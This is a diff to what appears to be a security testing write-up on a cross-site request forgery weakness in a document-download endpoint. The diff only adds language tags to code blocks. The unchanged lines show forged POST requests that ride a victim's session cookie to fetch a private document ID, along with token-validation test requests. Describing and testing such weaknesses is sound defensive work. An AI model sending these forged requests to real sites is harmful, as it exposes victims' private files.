@@ -34,14 +34,14 @@ Content-Type: application/x-www-form-urlencoded
 id=11111
 ```
 
-```
+```http
 HTTP/1.1 200 OK
 {"status": "success", "download_url": "/downloads/token/abc123"}
 ```
 
 ### Forged Request
 
-```
+```http
 POST /document_downloads/request_document_for_download HTTP/1.1
 Cookie: session=<victim_session>   <!-- browser sends automatically -->
 Content-Type: application/x-www-form-urlencoded
@@ -65,7 +65,7 @@ id=99999   <!-- victim's private document ID -->
 
 ### Testing Token Validation
 
-```
+```http
 POST /document_downloads/request_document_for_download HTTP/1.1
 Cookie: session=<valid_session>
 Content-Type: application/x-www-form-urlencoded
@@ -76,13 +76,13 @@ id=99999
 
 Also test with invalid token:
 
-```
+```text
 id=99999&authenticity_token=INVALID_TOKEN_VALUE
 ```
 
 ### JSON Endpoint Variant
 
-```
+```http
 POST /api/documents/access HTTP/1.1
 Cookie: session=<victim_session>
 Content-Type: application/x-www-form-urlencoded
